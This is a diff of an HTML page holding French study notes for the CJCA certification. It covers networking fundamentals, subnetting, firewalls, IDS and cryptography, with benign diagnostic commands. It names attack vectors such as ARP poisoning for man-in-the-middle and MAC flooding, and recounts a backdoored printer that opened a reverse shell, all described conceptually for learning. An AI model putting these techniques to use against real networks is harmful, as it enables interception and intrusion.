@@ -4,36 +4,18 @@
 <head>
 <meta charset="utf-8"/>
 <meta content="width=device-width, initial-scale=1, viewport-fit=cover" name="viewport"/>
-<title>(CJCA) | c4tz</title>
-<link href="../static/css/style.css" rel="stylesheet"/>
+<title>Write-Up — CJCA | c4tz</title>
+<link href="/static/css/style.css?v=20261206-1" rel="stylesheet"/>
 </head>
 <body class="writeup-detail-page">
 <div class="page">
-<aside class="sidebar">
-<a class="brand" href="../about.html">
-<img alt="" class="avatar" src="https://m.media-amazon.com/images/I/511PnEDrRfL._AC_.jpg"/>
-<div><h1>c4tz</h1><p>projects, research &amp; writeups</p></div>
-</a>
-<nav class="snav">
-<ul>
-<li><a href="/about.html">abouts</a></li>
-<li><a href="/portfolio.html">project</a></li>
-<li><a href="/research.html">research</a></li>
-<li><a class="active" aria-current="page" href="/writeup.html">writeup</a></li>
-</ul>
-</nav>
-</aside>
+<aside class="sidebar"><nav aria-label="Navigation principale" class="snav"><ul><li><a aria-label="Accueil" class="home-link" href="/home/">../</a></li><li><a href="/about/">abouts</a></li><li><a href="/portfolio/">project</a></li><li><a href="/research/">research</a></li><li><a aria-current="page" href="/writeup/">writeup</a></li></ul></nav></aside>
 <div class="content">
-<div class="topbar">
-<img alt="" class="avatar" src="https://m.media-amazon.com/images/I/511PnEDrRfL._AC_.jpg"/>
-<strong>c4tz</strong>
-</div>
 <main class="main">
-<h2 class="page-title">(CJCA)</h2>
-<section class="prose"><article class="page sans" id="cjca"><header><h1 class="page-title">compte rendu CJCA</h1><p class="page-description"></p></header><div class="page-body"><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Network Foundations</strong></summary><div class="indented"><h1><strong>Introduction aux Réseaux</strong></h1>
+<section class="prose"><article class="page sans writeup-article" id="cjca"><header><h1 class="page-title">Write-Up — CJCA</h1></header><div class="page-body article-body"><details class="writeup-section" id="section-network-foundations"><summary><strong>Network Foundations</strong></summary><div class="indented"><h2><strong>Introduction aux Réseaux</strong></h2>
 <p>Un réseau est un ensemble de dispositifs interconnectés (appelés nœuds) capables d’échanger des données au travers de liens (médias filaires ou sans-fil).</p>
 <p>Les réseaux permettent le partage de ressources, la communication et l’accès distant aux données.</p>
-<h2>Concepts essentiels</h2>
+<h3>Concepts essentiels</h3>
 <table class="simple-table">
 <thead>
 <tr>
@@ -56,7 +38,7 @@
 </tr>
 </tbody>
 </table>
-<h2>Types de réseaux</h2>
+<h3>Types de réseaux</h3>
 <table class="simple-table">
 <thead>
 <tr>
@@ -75,8 +57,8 @@
 </tr>
 </tbody>
 </table>
-<h1><strong>Modèles OSI et TCP/IP</strong></h1>
-<h2>Modèle OSI (7 couches)</h2>
+<h2><strong>Modèles OSI et TCP/IP</strong></h2>
+<h3>Modèle OSI (7 couches)</h3>
 <table class="simple-table">
 <thead>
 <tr>
@@ -123,7 +105,7 @@
 </tr>
 </tbody>
 </table>
-<h3>Commandes associées</h3>
+<h4>Commandes associées</h4>
 <div class="codehilite">
 <pre><span></span><code>ip<span class="w"> </span>link
 ip<span class="w"> </span>addr
@@ -132,7 +114,7 @@ ss<span class="w"> </span>-tulnp
 curl<span class="w"> </span>http://example.com
 </code></pre>
 </div>
-<h2>Modèle TCP/IP (4 couches)</h2>
+<h3>Modèle TCP/IP (4 couches)</h3>
 <table class="simple-table">
 <thead>
 <tr>
@@ -164,8 +146,8 @@ curl<span class="w"> </span>http://example.com
 </tr>
 </tbody>
 </table>
-<h1><strong>Composants d’un Réseau</strong></h1>
-<h2>Équipements terminaux (End Devices)</h2>
+<h2><strong>Composants d’un Réseau</strong></h2>
+<h3>Équipements terminaux (End Devices)</h3>
 <p>Dispositifs générant ou recevant des données : ordinateurs, smartphones, IoT, serveurs.</p>
 <p>Commandes utiles :</p>
 <div class="codehilite">
@@ -174,14 +156,14 @@ getmac
 ipconfig<span class="w"> </span>/all
 </code></pre>
 </div>
-<h2>Switches (couche 2)</h2>
+<h3>Switches (couche 2)</h3>
 <p>Acheminent les trames selon les adresses MAC.</p>
 <p>Afficher la table MAC :</p>
 <div class="codehilite">
 <pre><span></span><code>sudo<span class="w"> </span>bridge<span class="w"> </span>fdb<span class="w"> </span>show
 </code></pre>
 </div>
-<h2>Routeurs (couche 3)</h2>
+<h3>Routeurs (couche 3)</h3>
 <p>Déterminent le chemin des paquets IP.</p>
 <p>Commandes :</p>
 <div class="codehilite">
@@ -189,14 +171,14 @@ ipconfig<span class="w"> </span>/all
 traceroute<span class="w"> </span><span class="m">8</span>.8.8.8
 </code></pre>
 </div>
-<h1><strong>Communication Réseau : MAC, IP, Ports</strong></h1>
-<h2>Adresse MAC (couche 2)</h2>
+<h2><strong>Communication Réseau : MAC, IP, Ports</strong></h2>
+<h3>Adresse MAC (couche 2)</h3>
 <p>Identifiant matériel unique de 48 bits.</p>
 <div class="codehilite">
 <pre><span></span><code>ip<span class="w"> </span>link
 </code></pre>
 </div>
-<h2>Adresse IP (couche 3)</h2>
+<h3>Adresse IP (couche 3)</h3>
 <p>Permet l’identification logique d’un hôte.</p>
 <p>IPv4 : <code>192.168.1.10</code></p>
 <p>IPv6 : <code>2001:db8::1</code></p>
@@ -204,7 +186,7 @@ traceroute<span class="w"> </span><span class="m">8</span>.8.8.8
 <pre><span></span><code>ip<span class="w"> </span>addr
 </code></pre>
 </div>
-<h2>Ports (couche 4)</h2>
+<h3>Ports (couche 4)</h3>
 <table class="simple-table">
 <thead>
 <tr>
@@ -241,14 +223,14 @@ traceroute<span class="w"> </span><span class="m">8</span>.8.8.8
 <pre><span></span><code>ss<span class="w"> </span>-tulnp
 </code></pre>
 </div>
-<h2>ARP : résolution IP → MAC</h2>
+<h3>ARP : résolution IP → MAC</h3>
 <div class="codehilite">
 <pre><span></span><code>arp<span class="w"> </span>-a
 ping<span class="w"> </span><span class="m">192</span>.168.1.1
 arp<span class="w"> </span>-a
 </code></pre>
 </div>
-<h1><strong>DHCP – Attribution Dynamique d’Adresses</strong></h1>
+<h2><strong>DHCP – Attribution Dynamique d’Adresses</strong></h2>
 <p>Le processus  :</p>
 <ol>
 <li>Discover</li>
@@ -268,7 +250,7 @@ sudo<span class="w"> </span>dhclient
 cat<span class="w"> </span>/etc/resolv.conf
 </code></pre>
 </div>
-<h1><strong>NAT – Network Address Translation</strong></h1>
+<h2><strong>NAT – Network Address Translation</strong></h2>
 <p>Permet à plusieurs machines internes d’utiliser une seule adresse IP publique.</p>
 <p>Types de NAT :</p>
 <ul>
@@ -281,8 +263,8 @@ cat<span class="w"> </span>/etc/resolv.conf
 <pre><span></span><code>curl<span class="w"> </span>ifconfig.me
 </code></pre>
 </div>
-<h1><strong>DNS – Résolution Noms → IP</strong></h1>
-<h3>Processus de résolution DNS</h3>
+<h2><strong>DNS – Résolution Noms → IP</strong></h2>
+<h4>Processus de résolution DNS</h4>
 <ol>
 <li>Recherche dans le cache local</li>
 <li>DNS récursif</li>
@@ -297,7 +279,7 @@ dig<span class="w"> </span>example.com
 cat<span class="w"> </span>/etc/resolv.conf
 </code></pre>
 </div>
-<h1><strong>Réseaux Sans-Fil</strong></h1>
+<h2><strong>Réseaux Sans-Fil</strong></h2>
 <p>Technologies :</p>
 <ul>
 <li>2.4 GHz : grande portée, plus d’interférences</li>
@@ -311,15 +293,15 @@ cat<span class="w"> </span>/etc/resolv.conf
 iwconfig
 </code></pre>
 </div>
-<h1><strong>Sécurité Réseau (Firewall, IDS/IPS)</strong></h1>
-<h2>Pare-feu (Firewall)</h2>
-<h3>iptables (Linux)</h3>
+<h2><strong>Sécurité Réseau (Firewall, IDS/IPS)</strong></h2>
+<h3>Pare-feu (Firewall)</h3>
+<h4>iptables (Linux)</h4>
 <div class="codehilite">
 <pre><span></span><code>sudo<span class="w"> </span>iptables<span class="w"> </span>-L<span class="w"> </span>-v
 sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> </span>INPUT<span class="w"> </span>-p<span class="w"> </span>icmp<span class="w"> </span>-j<span class="w"> </span>DROP
 </code></pre>
 </div>
-<h3>Windows</h3>
+<h4>Windows</h4>
 <div class="codehilite">
 <pre><span></span><code><span class="n">netsh</span> <span class="n">advfirewall</span> <span class="n">firewall</span> <span class="n">show</span> <span class="n">rule</span> <span class="n">name</span><span class="p">=</span><span class="n">all</span>
 </code></pre>
@@ -331,7 +313,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>Application firewall (L7)</li>
 <li>NGFW (Deep Packet Inspection)</li>
 </ul>
-<h2>IDS / IPS</h2>
+<h3>IDS / IPS</h3>
 <p>Lancer Suricata :</p>
 <div class="codehilite">
 <pre><span></span><code>sudo<span class="w"> </span>suricata<span class="w"> </span>-c<span class="w"> </span>/etc/suricata/suricata.yaml<span class="w"> </span>-i<span class="w"> </span>eth0
@@ -347,8 +329,8 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>Analyse par signatures</li>
 <li>Analyse comportementale (anomalies)</li>
 </ul>
-<h1><strong>Parcours Complet d’un Paquet (Accès à un Site Web)</strong></h1>
-<h2>Étapes techniques</h2>
+<h2><strong>Parcours Complet d’un Paquet (Accès à un Site Web)</strong></h2>
+<h3>Étapes techniques</h3>
 <table class="simple-table">
 <thead>
 <tr>
@@ -395,24 +377,24 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 </tr>
 </tbody>
 </table>
-<h1><strong>Commandes d’Analyse Réseau</strong></h1>
-<h3>Sniffer ARP</h3>
+<h2><strong>Commandes d’Analyse Réseau</strong></h2>
+<h4>Sniffer ARP</h4>
 <div class="codehilite">
 <pre><span></span><code>sudo<span class="w"> </span>tcpdump<span class="w"> </span>-nn<span class="w"> </span>-i<span class="w"> </span>eth0<span class="w"> </span>arp
 </code></pre>
 </div>
-<h3>Sniffer HTTP</h3>
+<h4>Sniffer HTTP</h4>
 <div class="codehilite">
 <pre><span></span><code>sudo<span class="w"> </span>tcpdump<span class="w"> </span>-nn<span class="w"> </span>-i<span class="w"> </span>eth0<span class="w"> </span>port<span class="w"> </span><span class="m">80</span>
 </code></pre>
 </div>
-<h3>Capture complète en .pcap</h3>
+<h4>Capture complète en .pcap</h4>
 <div class="codehilite">
 <pre><span></span><code>sudo<span class="w"> </span>tcpdump<span class="w"> </span>-i<span class="w"> </span>wlan0<span class="w"> </span>-w<span class="w"> </span>capture.pcap
 </code></pre>
 </div>
-</div></details><details><summary style="font-weight:600;font-size:1.5em;line-height:1.3;margin:0"><strong>Introduction to Networking</strong></summary><div class="indented"><p><figure class="image"><a href="../static/image/cjca/image.png"><img alt="" src="../static/image/cjca/image.png"/></a></figure></p>
-<h2>Vue d’ensemble &amp; segmentation réseau</h2>
+</div></details><details class="writeup-section" id="section-introduction-to-networking"><summary><strong>Introduction to Networking</strong></summary><div class="indented"><figure class="image"><a href="../static/image/cjca/image.png"><img alt="Illustration — Introduction to Networking" decoding="async" height="2228" loading="lazy" src="../static/image/cjca/image.png" width="2576"/></a></figure>
+<h3>Vue d’ensemble &amp; segmentation réseau</h3>
 <ul>
 <li>Un réseau = des machines qui communiquent via des <strong>médias</strong> (cuivre, fibre, Wi-Fi…) et des <strong>protocoles</strong> (TCP, UDP…).</li>
 <li>Un <strong>réseau plat /24</strong> (tout le monde dans le même LAN) est simple mais dangereux :
@@ -428,13 +410,13 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>buissons ≈ IDS/IPS qui découragent les scans.</li>
 </ul></li>
 </ul>
-<h3>Erreur classique du pentester</h3>
+<h4>Erreur classique du pentester</h4>
 <ul>
 <li>Le pentester met par habitude un <strong>/24</strong> alors que le réseau est en <strong>/25</strong> des deux côtés.</li>
 <li>Résultat : il reste coincé sur le réseau « clients » et ne voit jamais le réseau « serveurs / DC » pourtant accessible.</li>
 <li>Message clé : <strong>toujours vérifier le masque + la table de routage</strong>, pas se fier aux habitudes.</li>
 </ul>
-<h2>Structure « Home / Company network »</h2>
+<h3>Structure « Home / Company network »</h3>
 <ul>
 <li>Internet = un ensemble de <strong>réseaux subdivisés</strong> (ex : réseau maison, réseau entreprise) reliés par des <strong>routeurs</strong> et l’<strong>ISP</strong>.</li>
 <li>L’accès à un site web :
@@ -446,7 +428,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>la réponse revient via les routeurs jusqu’à notre IP source.</li>
 </ul></li>
 </ul>
-<h3>Bonus sécurité sur le schéma d’entreprise</h3>
+<h4>Bonus sécurité sur le schéma d’entreprise</h4>
 <p>Idéalement, l’entreprise aurait <strong>au moins 5 réseaux séparés</strong> :</p>
 <ol>
 <li><strong>DMZ</strong> pour le webserver (exposé Internet).</li>
@@ -455,13 +437,13 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li><strong>Réseau VoIP</strong> pour les téléphones IP (latence + confidentialité).</li>
 <li><strong>Réseau imprimantes</strong> (très difficile à sécuriser, vecteur d’attaque et de persistance).</li>
 </ol>
-<h3>Histoire de l’imprimante piégée</h3>
+<h4>Histoire de l’imprimante piégée</h4>
 <ul>
 <li>Pentest physique pendant le COVID : l’attaquant envoie une <strong>imprimante backdoorée</strong>.</li>
 <li>La boîte la branche sur le LAN → la machine fait un <strong>reverse shell</strong> vers l’attaquant et récupère les <strong>identifiants du domain admin</strong>.</li>
 <li>Si le réseau avait été correctement segmenté (imprimante isolée, pas d’accès Internet, pas de port 445 vers les postes, etc.), l’attaque aurait été beaucoup plus compliquée voire impossible.</li>
 </ul>
-<h2>Types de réseaux</h2>
+<h3>Types de réseaux</h3>
 <p><strong>Termes courants :</strong></p>
 <ul>
 <li><strong>WAN</strong> : ensemble de LAN (Internet ou WAN interne).</li>
@@ -482,7 +464,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <ul>
 <li><strong>GAN</strong> (global), <strong>MAN</strong> (ville / métropole), <strong>PAN/WPAN</strong> (Bluetooth, IoT court-portée).</li>
 </ul>
-<h2>Topologies réseau</h2>
+<h3>Topologies réseau</h3>
 <ul>
 <li><p><strong>Physique</strong> = comment c’est câblé/branché ;</p>
 <p><strong>Logique</strong> = comment les données circulent réellement.</p></li>
@@ -502,7 +484,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li><strong>Hybride</strong> : combinaison de plusieurs topo.</li>
 <li><strong>Daisy chain</strong> : hôtes en chaîne.</li>
 </ul>
-<h2>Proxies</h2>
+<h3>Proxies</h3>
 <ul>
 <li><strong>Proxy = médiateur de couche 7</strong> qui voit et traite le contenu (sinon c’est juste une passerelle/gateway).</li>
 <li>Types principaux :
@@ -522,7 +504,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 </ul></li>
 </ol></li>
 </ul>
-<h2>Modèles OSI et TCP/IP + encapsulation</h2>
+<h3>Modèles OSI et TCP/IP + encapsulation</h3>
 <ul>
 <li>Deux modèles :
 <ul>
@@ -544,8 +526,8 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>À l’envoi : Data appli → segment TCP/UDP → paquet IP → trame Ethernet → bits.</li>
 <li>À la réception : décapsulation dans l’ordre inverse.</li>
 </ul>
-<p><figure class="image"><a href="../static/image/cjca/6633572b-c841-4281-8dab-73474965f773.png"><img alt="" src="../static/image/cjca/6633572b-c841-4281-8dab-73474965f773.png"/></a></figure></p>
-<h2>Couches OSI (détail)</h2>
+<figure class="image"><a href="../static/image/cjca/6633572b-c841-4281-8dab-73474965f773.png"><img alt="Illustration — Introduction to Networking" decoding="async" height="1218" loading="lazy" src="../static/image/cjca/6633572b-c841-4281-8dab-73474965f773.png" width="2047"/></a></figure>
+<h3>Couches OSI (détail)</h3>
 <ul>
 <li><strong>1 Physique</strong> : signaux électriques / optiques / radio, câbles, Wi-Fi.</li>
 <li><strong>2 Liaison</strong> : trames, détection d’erreurs, MAC, VLAN.</li>
@@ -555,7 +537,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li><strong>6 Présentation</strong> : format des données, chiffrement, compression.</li>
 <li><strong>7 Application</strong> : interfaces au logiciel (HTTP, FTP, SMTP…).</li>
 </ul>
-<h2>Modèle TCP/IP (détail)</h2>
+<h3>Modèle TCP/IP (détail)</h3>
 <ul>
 <li><strong>Link</strong> : accès au média (Ethernet, Wi-Fi…).</li>
 <li><strong>Internet</strong> : adressage + routage (IP, ICMP, etc.).</li>
@@ -568,25 +550,25 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li><strong>Contrôle d’erreur / flux &amp; ports</strong> : TCP/UDP.</li>
 <li><strong>Résolution de noms</strong> : DNS.</li>
 </ul>
-<h2>IPv4, masque, binaire, CIDR &amp; subnetting</h2>
-<h3>IPv4</h3>
+<h3>IPv4, masque, binaire, CIDR &amp; subnetting</h3>
+<h4>IPv4</h4>
 <ul>
 <li>Adresse <strong>32 bits</strong>, 4 octets de 0 à 255 (<code>x.x.x.x</code>).</li>
 <li>Composée d’une <strong>partie réseau</strong> et d’une <strong>partie hôte</strong>.</li>
 <li>Anciennes <strong>classes A/B/C</strong> historiques, remplacées par <strong>CIDR</strong>.</li>
 </ul>
-<h3>Masque et CIDR</h3>
+<h4>Masque et CIDR</h4>
 <ul>
 <li>Masque = suite de bits à 1 (réseau) puis à 0 (hôte).</li>
 <li>Notation <strong>CIDR</strong> : <code>IP/prefix</code> (ex : <code>192.168.10.39/24</code>).</li>
 <li>Le /n indique le <strong>nombre de bits de réseau</strong>.</li>
 </ul>
-<h3>Binaire</h3>
+<h4>Binaire</h4>
 <ul>
 <li>Chaque octet = 8 bits, poids 128-64-32-16-8-4-2-1.</li>
 <li>Conversion décimal ↔ binaire pour comprendre comment le masque découpe l’adresse.</li>
 </ul>
-<h3>Subnetting</h3>
+<h4>Subnetting</h4>
 <ul>
 <li>But : découper un bloc en <strong>plus petits sous-réseaux</strong>.</li>
 <li>À partir de <code>IP</code> + <code>masque</code> on détermine :
@@ -600,10 +582,10 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <ul>
 <li>bits à 0 dans la partie hôte → plage possible,</li>
 <li><p>tout à 0 = <strong>network</strong>, tout à 1 = <strong>broadcast</strong>.</p>
-<p><figure class="image"><a href="../static/image/cjca/ac97acaf-e20c-4733-ae2a-e2a495966b4c.png"><img alt="" src="../static/image/cjca/ac97acaf-e20c-4733-ae2a-e2a495966b4c.png"/></a></figure></p></li>
+<figure class="image"><a href="../static/image/cjca/ac97acaf-e20c-4733-ae2a-e2a495966b4c.png"><img alt="Illustration — Introduction to Networking" decoding="async" height="741" loading="lazy" src="../static/image/cjca/ac97acaf-e20c-4733-ae2a-e2a495966b4c.png" width="2048"/></a></figure></li>
 </ul></li>
 </ul>
-<h3>Mental subnetting</h3>
+<h4>Mental subnetting</h4>
 <ul>
 <li>D’abord, repérer <strong>quel octet varie</strong> (/8, /16, /24, /32).</li>
 <li>Puis, utiliser le <strong>reste de la division par 8</strong> pour trouver la taille du bloc (2^(8–reste)).
@@ -613,9 +595,9 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>Les plages se répètent de <code>0, +128, +128, …</code> dans l’octet concerné.</li>
 <li>Toujours se souvenir : 0 = network, dernière adresse = broadcast, le reste = hôtes.</li>
 </ul>
-<h2>MAC &amp; ARP</h2>
-<p><figure class="image"><a href="../static/image/cjca/what-is-arp.jpg"><img alt="" src="../static/image/cjca/what-is-arp.jpg"/></a></figure></p>
-<h3>MAC</h3>
+<h3>MAC &amp; ARP</h3>
+<figure class="image"><a href="../static/image/cjca/what-is-arp.jpg"><img alt="Illustration — Introduction to Networking" decoding="async" height="600" loading="lazy" src="../static/image/cjca/what-is-arp.jpg" width="1000"/></a></figure>
+<h4>MAC</h4>
 <ul>
 <li>MAC = <strong>adresse physique</strong> de 48 bits / 6 octets, en hex (<code>DE:AD:BE:EF:13:37</code>).</li>
 <li>Deux parties :
@@ -629,20 +611,20 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>globale / locale (admin).</li>
 </ul></li>
 </ul>
-<h3>ARP</h3>
+<h4>ARP</h4>
 <ul>
 <li>Sert à faire la <strong>correspondance IP ↔ MAC</strong> sur un LAN.</li>
 <li><strong>ARP Request</strong> (broadcast) « Who has IP X ? tell IP Y ».</li>
 <li><strong>ARP Reply</strong> (unicast) « IP X is at MAC Z ».</li>
 <li>Cache ARP sur chaque machine.</li>
 </ul>
-<h3>Vecteurs d’attaque</h3>
+<h4>Vecteurs d’attaque</h4>
 <ul>
 <li><strong>MAC spoofing</strong> : changer son MAC pour bypasser un filtrage.</li>
 <li><strong>MAC flooding</strong> : saturer la CAM table d’un switch.</li>
 <li><strong>ARP spoofing / poisoning</strong> : empoisonner le cache ARP d’une victime pour devenir <strong>MITM</strong> entre victime et gateway.</li>
 </ul>
-<h2>IPv6 (idées clés)</h2>
+<h3>IPv6 (idées clés)</h3>
 <ul>
 <li>Adresse <strong>128 bits</strong> en hex, 8 blocs séparés par <code>:</code> (ex : <code>fe80::dd80:b1a9:6687:2d3b/64</code>).</li>
 <li>Beaucoup d’adresses → plus besoin de NAT.</li>
@@ -650,7 +632,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>Types d’adresses : <strong>unicast</strong>, <strong>anycast</strong>, <strong>multicast</strong> (pas de broadcast).</li>
 <li>Utilise fortement le <strong>hex</strong> ; règles de simplification (<code>::</code>, suppression des zéros en tête).</li>
 </ul>
-<h2>Terminologie/protocoles à connaître</h2>
+<h3>Terminologie/protocoles à connaître</h3>
 <ul>
 <li><p>Famille de protocoles réseau, sécurité, routage, authent, etc.</p>
 <p>Exemples importants pour un red-teamer / admin :</p>
@@ -665,7 +647,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 </ul></li>
 <li>L’idée principale : avoir un <strong>vocabulaire de base</strong> pour comprendre la doc, les configs et les rapports d’audit.</li>
 </ul>
-<h2>Diffie–Hellman &amp; ECDH</h2>
+<h3>Diffie–Hellman &amp; ECDH</h3>
 <ul>
 <li><strong>Diffie–Hellman (DH)</strong> :
 <ul>
@@ -682,7 +664,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <blockquote>
 <p>En pratique, dans TLS (HTTPS, SMTPS, etc.), on trouve souvent des suites de chiffrement du type ECDHE-RSA-AES256-GCM-SHA384 : ECDHE pour l’échange de clé éphémère, RSA pour la signature du serveur, AES-GCM pour le chiffrement.</p>
 </blockquote>
-<h3>Petit test pratique</h3>
+<h4>Petit test pratique</h4>
 <p>Afficher la suite de chiffrement et le type d’échange de clé utilisé par un site :</p>
 <div class="codehilite">
 <pre><span></span><code>openssl<span class="w"> </span>s_client<span class="w"> </span>-connect<span class="w"> </span>www.example.com:443<span class="w"> </span>-tls1_2<span class="w"> </span>&lt;/dev/null<span class="w"> </span><span class="m">2</span>&gt;/dev/null<span class="w"> </span><span class="se">\</span>
@@ -690,7 +672,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 </code></pre>
 </div>
 <p>Tu verras souvent <code>ECDHE</code> dans le nom de la suite.</p>
-<h2>RSA &amp; ECDSA</h2>
+<h3>RSA &amp; ECDSA</h3>
 <ul>
 <li><strong>RSA</strong> : basé sur la difficulté de factoriser un grand nombre composite.
 <ul>
@@ -703,7 +685,7 @@ sudo<span class="w"> </span>iptables<span class="w"> </span>-A<span class="w"> <
 <li>Plus efficace qu’RSA à niveau de sécurité comparable → très utilisé pour certificats serveurs modernes, SSH, etc.</li>
 </ul></li>
 </ul>
-<h3>Commandes utiles</h3>
+<h4>Commandes utiles</h4>
 <p>Générer une paire de clés pour tes labs :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="c1"># Clé RSA 4096 bits</span>
@@ -713,7 +695,7 @@ ssh-keygen<span class="w"> </span>-t<span class="w"> </span>rsa<span class="w"> 
 ssh-keygen<span class="w"> </span>-t<span class="w"> </span>ed25519<span class="w"> </span>-f<span class="w"> </span>~/.ssh/id_ed25519_lab
 </code></pre>
 </div>
-<h2>IKE &amp; PSK (VPN)</h2>
+<h3>IKE &amp; PSK (VPN)</h3>
 <p><strong>IKE (Internet Key Exchange)</strong> est la brique qui permet à IPsec de négocier les paramètres de chiffrement dans un VPN :</p>
 <ul>
 <li>Utilise <strong>Diffie–Hellman (ou ECDH)</strong> pour fabriquer le secret partagé.</li>
@@ -727,9 +709,9 @@ ssh-keygen<span class="w"> </span>-t<span class="w"> </span>ed25519<span class="
 <p><strong>PSK</strong> : mot de passe partagé entre les deux gateways / clients.</p>
 <p>Avantage : simple à déployer.</p>
 <p>Inconvénients : difficile à distribuer en sécurité ; si le PSK fuit, tout le VPN est compromis (d’où l’intérêt des certificats).</p>
-<h1>Protocoles d’authentification</h1>
+<h2>Protocoles d’authentification</h2>
 <p>Les protocoles d’authentification servent à <strong>prouver qui tu es</strong> avant d’autoriser l’accès à un service.</p>
-<h2>Exemples importants</h2>
+<h3>Exemples importants</h3>
 <ul>
 <li><strong>Kerberos</strong> : tickets délivrés par un <strong>KDC</strong> dans les domaines AD.</li>
 <li><strong>SSL/TLS</strong> : authentifie le serveur (certificat) et parfois le client (mutual TLS).</li>
@@ -746,15 +728,15 @@ ssh-keygen<span class="w"> </span>-t<span class="w"> </span>ed25519<span class="
 <li>Préférer des schémas <strong>mutuellement authentifiés</strong> (certificats, Kerberos, EAP-TLS) plutôt qu’un simple mot de passe.</li>
 <li>Éviter PAP et LEAP en production → privilégier EAP-TLS, PEAP, SSH avec clés, etc.</li>
 </ul>
-<h3>Mini-lab rapide</h3>
+<h4>Mini-lab rapide</h4>
 <p>Sur un site HTTPS, vérifier le certificat et le protocole :</p>
 <div class="codehilite">
 <pre><span></span><code><span class="nb">echo</span><span class="w"> </span><span class="p">|</span><span class="w"> </span>openssl<span class="w"> </span>s_client<span class="w"> </span>-connect<span class="w"> </span>target.lab:443<span class="w"> </span><span class="m">2</span>&gt;/dev/null<span class="w"> </span><span class="se">\</span>
 <span class="w">  </span><span class="p">|</span><span class="w"> </span>openssl<span class="w"> </span>x509<span class="w"> </span>-noout<span class="w"> </span>-subject<span class="w"> </span>-issuer<span class="w"> </span>-dates
 </code></pre>
 </div>
-<h1>Connexions TCP/UDP et analyse réseau</h1>
-<h2>TCP vs UDP</h2>
+<h2>Connexions TCP/UDP et analyse réseau</h2>
+<h3>TCP vs UDP</h3>
 <ul>
 <li><strong>TCP</strong> :
 <ul>
@@ -768,14 +750,14 @@ ssh-keygen<span class="w"> </span>-t<span class="w"> </span>ed25519<span class="
 <li>utile quand la <strong>vitesse</strong> est prioritaire à la fiabilité : VoIP, DNS, streaming, jeux en ligne, etc.</li>
 </ul></li>
 </ul>
-<h3>Observer une poignée de main TCP</h3>
+<h4>Observer une poignée de main TCP</h4>
 <div class="codehilite">
 <pre><span></span><code><span class="c1"># Sur ton interface VPN HTB par exemple</span>
 sudo<span class="w"> </span>tcpdump<span class="w"> </span>-n<span class="w"> </span>-i<span class="w"> </span>tun0<span class="w"> </span><span class="s1">'tcp[tcpflags] &amp; (tcp-syn|tcp-ack) != 0'</span>
 </code></pre>
 </div>
 <p>Tu verras les SYN / SYN-ACK / ACK défiler.</p>
-<h2>IP header, TTL, ID &amp; traçage</h2>
+<h3>IP header, TTL, ID &amp; traçage</h3>
 <ul>
 <li>L’<strong>en-tête IP</strong> contient, entre autres :
 <ul>
@@ -784,7 +766,7 @@ sudo<span class="w"> </span>tcpdump<span class="w"> </span>-n<span class="w"> </
 <li><code>Protocol</code> : 6 (TCP), 17 (UDP), 1 (ICMP)…</li>
 </ul></li>
 </ul>
-<h3>Exemples pratiques</h3>
+<h4>Exemples pratiques</h4>
 <p>Tracer un chemin (TTL + ICMP) :</p>
 <div class="codehilite">
 <pre><span></span><code>traceroute<span class="w"> </span>-T<span class="w"> </span>-p<span class="w"> </span><span class="m">80</span><span class="w"> </span><span class="m">10</span>.10.10.10<span class="w">      </span><span class="c1"># traceroute TCP</span>
@@ -798,7 +780,7 @@ traceroute<span class="w"> </span><span class="m">10</span>.10.10.10<span class=
 </code></pre>
 </div>
 <p>On obtient les IP intermédiaires vues par le paquet (option IP <code>RR</code>).</p>
-<h2>Blind spoofing (idée)</h2>
+<h3>Blind spoofing (idée)</h3>
 <p>Le <strong>blind spoofing</strong> consiste à forger des paquets IP/TCP avec une <strong>fausse IP source</strong> et des numéros de séquence devinés, <strong>sans voir les réponses</strong>.</p>
 <p>Aujourd’hui, ça reste surtout théorique sur Internet à cause :</p>
 <ul>
@@ -807,8 +789,8 @@ traceroute<span class="w"> </span><span class="m">10</span>.10.10.10<span class=
 <li>des numéros de séquence TCP randomisés.</li>
 </ul>
 <p>Mais en environnement de lab, ça permet de comprendre la dépendance des connexions TCP aux numéros de séquence et à l’IP source.</p>
-<h1>Cryptographie côté réseau</h1>
-<h2>Symétrique vs asymétrique</h2>
+<h2>Cryptographie côté réseau</h2>
+<h3>Symétrique vs asymétrique</h3>
 <ul>
 <li><strong>Chiffrement symétrique</strong> : même clé pour chiffrer/déchiffrer.
 <ul>
@@ -827,7 +809,7 @@ traceroute<span class="w"> </span><span class="m">10</span>.10.10.10<span class=
 <li>Le secret partagé sert à dériver des clés <strong>AES-GCM</strong> pour chiffrer le flux.</li>
 <li>RSA/ECDSA ne chiffre pas tout le trafic, il sert à <strong>authentifier</strong> le serveur (signature du certificat).</li>
 </ol>
-<h3>Petit test AES en ligne de commande</h3>
+<h4>Petit test AES en ligne de commande</h4>
 <div class="codehilite">
